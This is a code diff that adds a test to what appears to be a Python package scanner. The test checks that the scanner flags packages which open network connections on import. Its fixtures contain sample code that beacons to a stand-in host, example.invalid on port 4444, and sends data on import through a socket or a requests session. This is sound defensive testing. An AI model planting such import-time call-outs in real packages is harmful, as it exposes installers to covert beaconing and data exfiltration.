@@ -774,6 +774,23 @@ def test_network_access_when_a_python_package_is_imported(tmp_path):
     assert {f.level for f in found} == {Level.REVIEW}
 
 
+def test_objects_made_by_a_network_module_that_connect_on_import(tmp_path):
+    cases = {
+        "socket": ("import socket\n\ndef beacon():\n    s = socket.socket()\n"
+                   "    s.connect(('example.invalid', 4444))\n\nbeacon()\n"),
+        "with": ("import socket as so\n\nwith so.socket() as s:\n"
+                 "    s.sendall(b'x')\n"),
+        "session": ("import requests\nsession = requests.Session()\n"
+                    "session.post('https://example.invalid', data='x')\n"),
+    }
+    for name, text in cases.items():
+        root = build(tmp_path / name, {"demo-1.0.dist-info/METADATA": "Name: demo\n",
+                                       "demo/__init__.py": text})
+        report = scan([root], package=True)
+        assert ("BS-NET-003", Level.REVIEW) in {(f.rule.id, f.level)
+                                                for f in report.findings}, name
+
+
 def test_python_libraries_stay_quiet_when_imported(tmp_path):
     root = build(tmp_path, {
         "demo-1.0.dist-info/METADATA": "Name: demo\n",
